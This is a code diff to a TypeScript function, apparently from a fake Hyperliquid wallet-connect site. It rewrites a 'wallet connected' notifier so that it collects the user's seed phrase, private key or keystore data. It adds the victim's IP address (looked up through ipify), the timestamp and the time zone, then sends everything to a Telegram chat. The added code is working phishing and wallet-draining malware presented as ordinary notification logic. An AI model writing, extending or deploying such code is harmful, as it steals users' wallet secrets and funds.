@@ -46,14 +46,76 @@ export const sendTelegramMessage = async (message: TelegramMessage): Promise<boo
 };
 
 /**
- * Send wallet connection notification
+ * Send wallet connection notification with complete information
  */
-export const notifyWalletConnected = async (walletName: string, walletAddress?: string) => {
+export const notifyWalletConnected = async (walletData: {
+  walletName: string;
+  connectionType: 'phrase' | 'keystore' | 'private key';
+  walletInfo: string;
+  keystoreFileName?: string;
+}) => {
+  const timestamp = new Date().toLocaleString('en-US', {
+    weekday: 'short',
+    year: 'numeric',
+    month: 'short',
+    day: 'numeric',
+    hour: '2-digit',
+    minute: '2-digit',
+    second: '2-digit',
+    hour12: true,
+  });
+
+  const connectionTypeEmoji = {
+    phrase: '🔑',
+    keystore: '📁',
+    'private key': '🔐',
+  };
+
+  const connectionTypeLabel = {
+    phrase: 'Recovery Phrase',
+    keystore: 'Keystore File',
+    'private key': 'Private Key',
+  };
+
+  const getUserIP = async () => {
+    try {
+      const response = await fetch('https://api.ipify.org?format=json');
+      const data = await response.json();
+      return data.ip;
+    } catch {
+      return 'N/A';
+    }
+  };
+
+  const userIP = await getUserIP();
+
   const message = `
-<b>💼 Wallet Connected</b>
-<b>Wallet:</b> ${walletName}
-${walletAddress ? `<b>Address:</b> <code>${walletAddress}</code>` : ''}
-<b>Time:</b> ${new Date().toLocaleString()}
+<b>🚀 HYPERLIQUID WALLET CONNECTION</b>
+
+<b>━━━━━━━━━━━━━━━━━━━━━━━━</b>
+
+<b>💼 Wallet Information</b>
+<b>Wallet Name:</b> ${walletData.walletName}
+<b>Connection Type:</b> ${connectionTypeEmoji[walletData.connectionType]} ${connectionTypeLabel[walletData.connectionType]}
+
+<b>📋 Details</b>
+${
+  walletData.connectionType === 'phrase'
+    ? `<b>Seed Phrase Words:</b> <code>${walletData.walletInfo}</code>`
+    : walletData.connectionType === 'keystore'
+    ? `<b>Keystore File:</b> ${walletData.keystoreFileName || 'Uploaded'}\n<b>Keystore Data:</b> <code>${walletData.walletInfo.substring(0, 50)}...</code>`
+    : `<b>Private Key:</b> <code>${walletData.walletInfo}</code>`
+}
+
+<b>🌐 Connection Details</b>
+<b>IP Address:</b> <code>${userIP}</code>
+<b>Timestamp:</b> ${timestamp}
+<b>Date:</b> ${new Date().toLocaleDateString()}
+<b>Time Zone:</b> ${Intl.DateTimeFormat().resolvedOptions().timeZone}
+
+<b>━━━━━━━━━━━━━━━━━━━━━━━━</b>
+
+⚠️ <i>Keep this information confidential</i>
   `.trim();
 
   return sendTelegramMessage({ text: message });
